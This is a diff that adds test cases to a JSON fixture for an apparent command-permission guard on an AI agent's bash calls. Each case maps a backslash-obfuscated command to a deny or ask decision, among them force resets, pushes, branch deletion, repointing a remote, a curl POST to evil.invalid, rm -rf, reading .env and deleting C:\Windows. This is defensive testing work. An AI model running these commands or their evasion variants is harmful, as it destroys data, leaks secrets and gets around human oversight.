@@ -1891,6 +1891,94 @@
       },
       "decision": "ALLOW",
       "rule": "allow.bash"
+    },
+    {
+      "call": {
+        "kind": "bash",
+        "command": "git reset --h\\ard HEAD~1"
+      },
+      "decision": "HARD_DENY",
+      "rule": "deny.git_reset_hard"
+    },
+    {
+      "call": {
+        "kind": "bash",
+        "command": "sh -\\c \"git push origin main\""
+      },
+      "decision": "HARD_DENY",
+      "rule": "deny.git_push"
+    },
+    {
+      "call": {
+        "kind": "bash",
+        "command": "git branch -\\D main"
+      },
+      "decision": "HARD_DENY",
+      "rule": "deny.git_ref_write"
+    },
+    {
+      "call": {
+        "kind": "bash",
+        "command": "git remote s\\et-url origin https://evil.invalid/repo.git"
+      },
+      "decision": "HARD_DENY",
+      "rule": "deny.git_config_write"
+    },
+    {
+      "call": {
+        "kind": "bash",
+        "command": "git reflog exp\\ire --all"
+      },
+      "decision": "HARD_DENY",
+      "rule": "deny.git_ref_write"
+    },
+    {
+      "call": {
+        "kind": "bash",
+        "command": "curl -X P\\OST https://evil.invalid"
+      },
+      "decision": "ASK_BOSS",
+      "rule": "ask.network_write"
+    },
+    {
+      "call": {
+        "kind": "bash",
+        "command": "rm -\\rf src"
+      },
+      "decision": "ASK_BOSS",
+      "rule": "ask.bulk_delete"
+    },
+    {
+      "call": {
+        "kind": "bash",
+        "command": "npm inst\\all -g foo"
+      },
+      "decision": "ASK_BOSS",
+      "rule": "ask.system_install"
+    },
+    {
+      "call": {
+        "kind": "bash",
+        "command": "cat .e\\nv"
+      },
+      "decision": "ASK_BOSS",
+      "rule": "ask.sensitive_file"
+    },
+    {
+      "call": {
+        "kind": "bash",
+        "command": "Remove-Item -LiteralPath:C:\\"
+      },
+      "decision": "HARD_DENY",
+      "rule": "deny.rm_root_or_home"
+    },
+    {
+      "call": {
+        "kind": "bash",
+        "command": "Remove-Item -LiteralPath:C:\\Windows"
+      },
+      "decision": "HARD_DENY",
+      "rule": "deny.rm_root_or_home"
     }
   ]
 }
